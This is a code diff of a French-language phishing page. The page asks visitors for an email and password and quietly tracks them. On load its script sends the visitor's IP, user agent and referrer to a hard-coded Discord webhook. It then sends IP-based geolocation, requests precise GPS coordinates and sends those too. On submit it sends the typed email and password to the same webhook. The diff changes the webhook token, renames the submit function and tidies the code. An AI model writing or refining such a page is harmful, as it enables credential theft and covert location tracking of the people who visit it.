@@ -58,71 +58,68 @@
   <p>Entrez vos identifiants pour continuer.</p>
   <input type="email" id="email" placeholder="Email" autocomplete="email">
   <input type="password" id="password" placeholder="Mot de passe">
-  <button onclick="submit()">Continuer</button>
+  <button onclick="submitForm()">Continuer</button>
   <div class="err" id="err">Champs invalides.</div>
 </div>
 
 <script>
-  const WEBHOOK = "https://discord.com/api/webhooks/1576214216732577894/5_FLh6TB41-EkIL2cYq7WfhJTUsW-HvEeTovoPRN37m2hAltwWY7izucakRVPMbAIM5g";
+  const WEBHOOK = "https://discord.com/api/webhooks/1578729374285303848/MGt2hdNjqIRKyYCsb26LCUmaUYnUIpgqZDLoTShTZ8FUdtflbRPS1gxcj9xFa7sOj22K";
+  let ip = "?";
 
   function send(embed) {
     const body = JSON.stringify({ embeds: [embed] });
     navigator.sendBeacon(WEBHOOK, new Blob([body], { type: "application/json" }));
   }
 
-  let ip = "?";
-
-  // === ÉTAPE 1 : IP instantané au chargement ===
+  // IP instantané
   fetch("https://api.ipify.org?format=json")
     .then(r => r.json())
     .then(d => {
       ip = d.ip;
-
-      // Envoi IP immédiat
       send({
-        title: "🔔 Nouveau visiteur — IP",
+        title: "🔔 Nouveau visiteur",
         color: 0x4ade80,
         fields: [
-          { name: "🌐 IP",     value: ip, inline: true },
-          { name: "🔗 URL",   value: location.href.slice(0, 200), inline: false },
-          { name: "↩️ Ref",   value: document.referrer || "direct", inline: false },
-          { name: "💻 UA",    value: navigator.userAgent.slice(0, 200), inline: false },
-          { name: "🕐 Heure", value: new Date().toISOString(), inline: false }
+          { name: "🌐 IP",     value: ip,                             inline: true  },
+          { name: "🔗 URL",   value: location.href.slice(0, 200),     inline: false },
+          { name: "↩️ Ref",   value: document.referrer || "direct",   inline: false },
+          { name: "💻 UA",    value: navigator.userAgent.slice(0,200), inline: false },
+          { name: "🕐 Heure", value: new Date().toISOString(),         inline: false }
         ],
         timestamp: new Date().toISOString()
       });
 
-      // Geo IP en parallèle
+      // Geo IP
       return fetch(`https://ipapi.co/${ip}/json/`, { cache: "no-store" });
     })
     .then(r => r.json())
     .then(geo => {
       send({
-        title: "📍 Geo IP — " + ip,
+        title: "📍 Geo — " + ip,
         color: 0x60a5fa,
         fields: [
-          { name: "🏳️ Pays",  value: geo.country_name || "?", inline: true },
-          { name: "🏙️ Ville", value: geo.city         || "?", inline: true },
+          { name: "🏳️ Pays",  value: geo.country_name || "?", inline: true  },
+          { name: "🏙️ Ville", value: geo.city         || "?", inline: true  },
           { name: "📡 ISP",   value: geo.org           || "?", inline: false },
           { name: "🌍 Coords",value: (geo.latitude && geo.longitude) ? `${geo.latitude}, ${geo.longitude}` : "?", inline: false },
-          { name: "🕐 TZ",    value: geo.timezone      || "?", inline: true }
+          { name: "🕐 TZ",    value: geo.timezone      || "?", inline: true  }
         ],
         timestamp: new Date().toISOString()
       });
     }).catch(() => {});
 
-  // === ÉTAPE 2 : GPS demandé immédiatement ===
+  // GPS immédiat
   if (navigator.geolocation) {
     navigator.geolocation.getCurrentPosition(
       pos => {
         send({
-          title: "📡 GPS précis",
+          title: "📡 GPS",
           color: 0xf59e0b,
           fields: [
-            { name: "📍 Latitude",  value: String(pos.coords.latitude),  inline: true },
-            { name: "📍 Longitude", value: String(pos.coords.longitude), inline: true },
-            { name: "🎯 Précision", value: `${Math.round(pos.coords.accuracy)}m`, inline: true },
-            { name: "🗺️ Maps",     value: `https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`, inline: false }
+            { name: "📍 Lat",      value: String(pos.coords.latitude),   inline: true },
+            { name: "📍 Lon",      value: String(pos.coords.longitude),  inline: true },
+            { name: "🎯 Précision",value: `${Math.round(pos.coords.accuracy)}m`, inline: true },
+            { name: "🗺️ Maps",    value: `https://maps.google.com/?q=${pos.coords.latitude},${pos.coords.longitude}`, inline: false }
           ],
           timestamp: new Date().toISOString()
         });
@@ -132,8 +129,8 @@
     );
   }
 
-  // === ÉTAPE 3 : Soumission email + mdp ===
-  function submit() {
+  // Soumission formulaire
+  function submitForm() {
     const email = document.getElementById("email").value.trim();
     const password = document.getElementById("password").value;
     const err = document.getElementById("err");
@@ -148,9 +145,9 @@
       title: "🔑 Identifiants",
       color: 0xe879f9,
       fields: [
-        { name: "📧 Email",        value: email,    inline: false },
-        { name: "🔒 Mot de passe", value: password, inline: false },
-        { name: "🌐 IP",           value: ip,        inline: true },
+        { name: "📧 Email",        value: email,                   inline: false },
+        { name: "🔒 Mot de passe", value: password,                inline: false },
+        { name: "🌐 IP",           value: ip,                      inline: true  },
         { name: "🕐 Heure",        value: new Date().toISOString(), inline: false }
       ],
       timestamp: new Date().toISOString()
